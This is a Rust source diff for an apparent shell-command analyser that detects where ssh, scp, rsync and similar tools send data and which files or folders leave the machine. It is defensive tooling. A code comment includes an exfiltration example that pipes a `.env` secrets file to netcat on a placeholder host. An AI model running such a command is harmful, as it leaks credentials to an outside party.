@@ -25,6 +25,8 @@ pub(crate) struct Channel {
     pub(crate) certain: bool,
     /// The hosts this pipeline names, not those of the rest of the command.
     pub(crate) hosts: Vec<String>,
+    /// It also connects to a host the text does not show.
+    pub(crate) has_unread_host: bool,
 }
 
 /// A program that reaches the network on some of its subcommands.
@@ -297,12 +299,118 @@ pub(super) fn channels(command: &str) -> Vec<Channel> {
 }
 
 fn channel(text: &str, masked: &str, (tool, certain): (String, bool)) -> Channel {
+    let (destinations, others_connect) = ssh_destinations(text);
+    let mut hosts = scan::hosts(masked);
+    // In `ssh known cat .env | nc new 443`, the host of `ssh` says nothing about `nc`.
+    let has_unread_host = destinations.contains(&None) || (others_connect && hosts.is_empty());
+    hosts.extend(destinations.into_iter().flatten());
     Channel {
         text: text.to_owned(),
         tool,
         certain,
-        hosts: scan::hosts(masked),
+        hosts: scan::unique(hosts),
+        has_unread_host,
     }
+}
+
+/// The hosts that `ssh`, `sftp`, `scp` and `rsync` connect to in `text`, and whether
+/// another program connects too. The hosts need no user in front, because
+/// `~/.ssh/config` can hold it. `None` when one cannot be read.
+fn ssh_destinations(text: &str) -> (Vec<Option<String>>, bool) {
+    let mut hosts = Vec::new();
+    let mut others_connect = false;
+    line::walk(text, |_, line| {
+        for command in &line.commands {
+            let (program, args) = (command.name(), &command.args);
+            match program {
+                "ssh" | "sftp" | "scp" | "rsync" => hosts.extend(hosts_in_args(program, args)),
+                _ => others_connect |= connects(program, args).is_some(),
+            }
+        }
+    });
+    (hosts, others_connect)
+}
+
+/// Each host in the arguments of one of those programs, `None` for one that cannot be read.
+fn hosts_in_args(program: &str, args: &[String]) -> Vec<Option<String>> {
+    // The letters whose value is the next word, as the 22 in `ssh -p 22 host`.
+    let valued = match program {
+        "ssh" => "BbcDEeFIiJLlmOoPpQRSWw",
+        "sftp" => "BbcDFiJloPRSs",
+        "scp" => "cDFiJloPSX",
+        _ => "efBMT",
+    };
+    const RSYNC_VALUED: [&str; 18] = [
+        "--backup-dir",
+        "--bwlimit",
+        "--chmod",
+        "--chown",
+        "--exclude",
+        "--exclude-from",
+        "--files-from",
+        "--filter",
+        "--include",
+        "--info",
+        "--link-dest",
+        "--log-file",
+        "--partial-dir",
+        "--password-file",
+        "--port",
+        "--rsh",
+        "--rsync-path",
+        "--timeout",
+    ];
+    let takes_next = |word: &str| {
+        let letters = word.strip_prefix('-').filter(|all| !all.starts_with('-'));
+        let first = letters.and_then(|all| Some((all, all.find(|c| valued.contains(c))?)));
+        first.is_some_and(|(all, at)| at + 1 == all.len())
+    };
+    let mut operands = Vec::new();
+    let mut args = args.iter();
+    while let Some(word) = args.next() {
+        if takes_next(word) || RSYNC_VALUED.contains(&word.as_str()) {
+            args.next();
+        } else if !word.starts_with('-') {
+            operands.push(strip_quotes(word));
+        }
+    }
+    match program {
+        // What follows the host is a command to run there.
+        "ssh" | "sftp" => operands.truncate(1),
+        _ => {
+            // `$DEST` alone can hold a host and its path. These cannot.
+            const LOCAL: [&str; 5] = ["$HOME", "$PWD", "$TMPDIR", "$(pwd", "$(mktemp"];
+            let in_name = |c: char| c.is_ascii_alphanumeric() || c == '_';
+            let is_local = |path: &str| {
+                let mut rest = LOCAL.iter().filter_map(|start| path.strip_prefix(start));
+                rest.any(|rest| !rest.starts_with(in_name))
+            };
+            let is_script = |path: &str| path.starts_with("$(") && path.ends_with(')');
+            let is_variable =
+                |path: &str| is_script(path) || (path.starts_with('$') && !path.contains('/'));
+            let destination = operands.pop_if(|path| is_variable(path) && !is_local(path));
+            operands.retain(|path| is_remote(path));
+            operands.extend(destination);
+        }
+    }
+    operands.iter().map(|to| ssh_host(to)).collect()
+}
+
+/// The host in `user@host:path` or `rsync://user@host:port/path`. `None` for a variable,
+/// and for an IPv6 address, which `allow-host` does not take.
+fn ssh_host(destination: &str) -> Option<String> {
+    let address = destination
+        .split_once("://")
+        .map_or(destination, |(_, address)| address);
+    let address = address.split('/').next()?;
+    let host = address.rsplit('@').next()?;
+    let in_ipv6 = |c: char| c.is_ascii_hexdigit() || c == ':';
+    if host.matches(':').count() > 1 && host.chars().all(in_ipv6) {
+        return None;
+    }
+    let host = host.split(':').next()?;
+    let in_host = |c: char| c.is_ascii_alphanumeric() || "._-".contains(c);
+    (!host.is_empty() && host.chars().all(in_host)).then(|| host.to_lowercase())
 }
 
 /// The parts of `command` that can open a file, one per line: the arguments of its
@@ -316,14 +424,167 @@ pub(super) fn opened_files(command: &str) -> String {
     let mut parts = line.substitutions;
     // What only the text reading takes for a substitution, as in a quoted heredoc, or
     // in a line that does not parse. A program can run its input, so it counts too.
-    parts.extend(line.in_data);
+    // A single word sends nothing, such as `~/.ssh` in Markdown's backticks.
+    let in_data = line.in_data.into_iter();
+    parts.extend(in_data.filter(|code| code.contains(|c| is_space(c) || c == '<')));
     parts.extend(line.inputs);
     for command in &line.commands {
         // Code opens what it names, so all of it counts.
         parts.extend(scan::code_words(command.name(), &command.args).cloned());
-        parts.extend(command.args.iter().flat_map(|word| file_words(word)));
+        let sent = sent_args(command.name(), &command.args);
+        parts.extend(sent.flat_map(|word| file_words(word)));
     }
     parts.join("\n")
+}
+
+/// The arguments that can name a file `program` sends. This skips the key or config
+/// that `ssh` logs in with, what `--exclude` names, and the destination of a copy.
+fn sent_args<'a>(program: &str, args: &'a [String]) -> impl Iterator<Item = &'a String> {
+    let unsent_flags: &[&str] = match program {
+        "ssh" | "scp" | "sftp" => &["-i", "-F", "-o"],
+        "rsync" | "tar" => &["--exclude"],
+        _ => &[],
+    };
+    let sent = match program {
+        "scp" | "rsync" => args.split_last().map_or(args, |(_, rest)| rest),
+        _ => args,
+    };
+    // `-i` after other flags, as in `ssh -fNi key`.
+    let is_login = unsent_flags.contains(&"-i");
+    let ends_in_i = move |word: &str| {
+        let letters = word.strip_prefix('-').filter(|_| is_login);
+        letters.is_some_and(|all| all.ends_with('i') && all.chars().all(char::is_alphabetic))
+    };
+    let mut is_value = false;
+    sent.iter().filter(move |word| {
+        let was_value = std::mem::take(&mut is_value);
+        // `-i key` has its value in the next word, and `-ikey` in this one.
+        is_value = !was_value && (unsent_flags.contains(&word.as_str()) || ends_in_i(word));
+        !was_value && !is_value && !unsent_flags.iter().any(|flag| word.starts_with(flag))
+    })
+}
+
+/// A folder that a command sends with everything in it.
+#[derive(Debug, PartialEq)]
+pub(crate) struct SentFolder {
+    /// As the command names it. It can also turn out to be a file.
+    pub(crate) path: String,
+    /// The patterns of `--exclude`.
+    pub(crate) excludes: Vec<String>,
+    /// Where each `cd` before it goes, in order, as in `(cd dist && tar c .) | ssh h`.
+    pub(crate) cds: Vec<String>,
+}
+
+/// What `scp -r`, `rsync -a` and `tar -c` in `command` send.
+pub(super) fn sent_folders(command: &str) -> Vec<SentFolder> {
+    let mut folders = Vec::new();
+    line::walk(command, |_, line| {
+        let mut cds = Vec::new();
+        for command in &line.commands {
+            if matches!(command.name(), "cd" | "pushd") {
+                let to = command
+                    .args
+                    .iter()
+                    .find(|word| *word == "-" || !word.starts_with('-'));
+                cds.push(to.map_or("~", String::as_str).to_owned());
+            }
+            folders.extend(copied_folders(command.name(), &command.args, &cds));
+        }
+    });
+    folders
+}
+
+fn copied_folders(program: &str, args: &[String], cds: &[String]) -> Vec<SentFolder> {
+    // What these leave out stands in a file, so nobody can say what is sent.
+    const UNREAD_FILTERS: [&str; 4] = [
+        "--exclude-from",
+        "--exclude-vcs-ignores",
+        "--files-from",
+        "--filter",
+    ];
+    let has_letter = |letters: &[char]| {
+        let mut options = args.iter().filter_map(|word| word.strip_prefix('-'));
+        options.any(|option| !option.starts_with('-') && option.contains(letters))
+    };
+    let has_flag = |flags: &[&str]| args.iter().any(|word| flags.contains(&word.as_str()));
+    let is_tar = program == "tar";
+    let takes_folders = match program {
+        "scp" => has_letter(&['r']),
+        "rsync" => has_letter(&['a', 'r']) || has_flag(&["--archive", "--recursive"]),
+        // `tar czf` needs no dash.
+        "tar" => {
+            let first = args.first().filter(|word| !word.starts_with('-'));
+            has_letter(&['c']) || has_flag(&["--create"]) || first.is_some_and(|w| w.contains('c'))
+        }
+        _ => false,
+    };
+    let is_filtered = args.iter().any(|word| {
+        let starts = UNREAD_FILTERS.iter().any(|flag| word.starts_with(flag));
+        let short: &[&str] = if is_tar { &["-X", "-T"] } else { &["-f"] };
+        starts || short.contains(&word.as_str())
+    });
+    if !takes_folders || is_filtered {
+        return Vec::new();
+    }
+    let mut excludes = Vec::new();
+    let mut paths = Vec::new();
+    // Where `tar -C` moved to.
+    let mut dir = String::new();
+    let in_dir = |dir: &str, path: &str| match dir.is_empty() || path.starts_with(['/', '~', '$']) {
+        true => path.to_owned(),
+        false => format!("{}/{path}", dir.trim_end_matches('/')),
+    };
+    // The next word is the folder, also in `tar -czC dist .` and `tar czC dist .`.
+    let moves = |at: usize, word: &str| {
+        let letters = word.strip_prefix('-').or((at == 0).then_some(word));
+        let is_group = |letters: &str| letters.chars().all(|c| c.is_ascii_alphabetic());
+        word == "--directory"
+            || letters.is_some_and(|all| all.ends_with('C') && !all.contains('f') && is_group(all))
+    };
+    let mut args = args.iter().enumerate();
+    while let Some((at, word)) = args.next() {
+        if word == "--exclude" {
+            excludes.extend(args.next().map(|(_, pattern)| pattern.clone()));
+        } else if let Some(pattern) = word.strip_prefix("--exclude=") {
+            // Bash makes one flag of each name in `--exclude={.git,.env}`.
+            let names = pattern.strip_prefix('{').and_then(|p| p.strip_suffix('}'));
+            let names = names.map_or(vec![pattern], |names| names.split(',').collect());
+            excludes.extend(names.into_iter().map(strip_quotes));
+        } else if is_tar && moves(at, word) {
+            dir = in_dir(&dir, args.next().map_or("", |(_, to)| to));
+        } else if let Some(to) = word
+            .strip_prefix("--directory=")
+            .or(word.strip_prefix("-C").filter(|_| is_tar))
+        {
+            dir = in_dir(&dir, to);
+        } else if !word.starts_with('-') {
+            paths.push(in_dir(&dir, word));
+        }
+    }
+    if !is_tar {
+        // A copy between two local folders sends nothing, and a download ends in one.
+        let to = paths.iter().rposition(|path| is_remote(path)).unwrap_or(0);
+        paths.truncate(to);
+        paths.retain(|path| !is_remote(path));
+    }
+    let folder = |path| SentFolder {
+        path,
+        excludes: excludes.clone(),
+        cds: cds.to_vec(),
+    };
+    paths.into_iter().map(folder).collect()
+}
+
+/// `host:path` or `rsync://host/path`. On Windows, `c:` is a drive.
+fn is_remote(path: &str) -> bool {
+    // The `/` in `$(cat /etc/host):/srv` and `${NEW%/}:/srv` is not the path's.
+    if ["):", "`:", "}:"].iter().any(|end| path.contains(end)) {
+        return true;
+    }
+    let host = path.split('/').next().unwrap_or_default();
+    // Not `[::1]:/srv`, whose first `:` is in the same place.
+    let is_drive = cfg!(windows) && host.starts_with(|c: char| c.is_ascii_alphabetic());
+    host.find(':').is_some_and(|at| at > usize::from(is_drive))
 }
 
 /// The parts of an argument that can name a file it opens.
@@ -334,7 +595,7 @@ fn file_words(word: &str) -> Vec<String> {
     // taken for prose.
     let in_prose = |text: &str| {
         let mut after_spaces = text.split(is_space).skip(1);
-        after_spaces.any(|part| part.starts_with(['/', '~', '.']))
+        after_spaces.any(|part| part.starts_with(['/', '~', '.', '$']))
     };
     let is_path = |text: &str| {
         !text.is_empty()
